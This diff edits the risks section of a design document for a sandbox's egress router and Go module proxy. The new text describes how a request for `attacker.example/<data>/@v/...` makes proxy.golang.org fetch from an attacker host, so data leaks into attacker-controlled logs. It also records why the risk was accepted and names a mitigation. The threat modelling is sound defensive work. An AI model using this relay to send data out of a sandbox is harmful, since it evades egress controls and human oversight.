@@ -463,7 +463,13 @@ The sidecar's egress router sends exactly the vault's service hosts to the vault
 reads `HTTPS_PROXY` and the CA the pod already has. A new egress host is a widening (`vaultCovers`): the vault's live
 sessions are revoked and re-judged like any added service.
 
-Risks: the module proxy is a public service, so a definition with it can read any public module (and send data in a
-request path to it, as to any allowed host: the pod has no private data the proxy could not already be asked about
-through the model's own egress, and the vault's deny policy still refuses every other host). It carries no credential.
-`worker-ukubi-game` enables it.
+Risks: a request for `attacker.example/<data>/@v/...` makes `proxy.golang.org` (and `sum.golang.org`) fetch
+`https://attacker.example/<data>?go-get=1`, so data reaches logs the attacker controls, which no other allowed host
+offers. Accepted: the pod holds no real secret (placeholders only), only repo content and the prompt, for a reviewed
+push-mode coder, and repo sessions already have open egress, so this is no wider than a repo session. Follow-up if this
+is ever not acceptable: a fixed module set (vendor, or `GOFLAGS=-mod=readonly` with a pre-filled cache).
+
+ukubi-game needs `github.com/MohammadBnei/mountain` through `proxy.golang.org`, so that GitHub mirror must stay public.
+
+Verification: the passthrough match and the deny policy were checked with `curl` through the proxy (above); not yet
+verified with a full `go mod download` (zips, sumdb). `worker-ukubi-game` enables it.
